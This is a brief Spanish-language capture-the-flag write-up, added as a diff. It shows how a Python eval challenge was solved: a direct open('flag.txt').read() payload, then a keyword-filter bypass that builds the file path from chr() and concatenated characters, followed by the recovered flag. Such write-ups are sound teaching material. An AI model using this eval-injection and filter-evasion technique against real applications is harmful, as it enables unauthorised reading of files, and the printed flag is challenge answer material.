@@ -1,0 +1,10 @@
+primero sabiendo que es un eval intentamos
+
+open("flag.txt").read()
+vemos que hay key words que no nos deja usar probamos otro payload
+
+open(chr(47)+'f'+'l'+'a'+'g'+'.'+'t'+'x'+'t').read()
+
+listo
+
+academy{D0nt_Use_Unsecure_f@nctions3c786087}
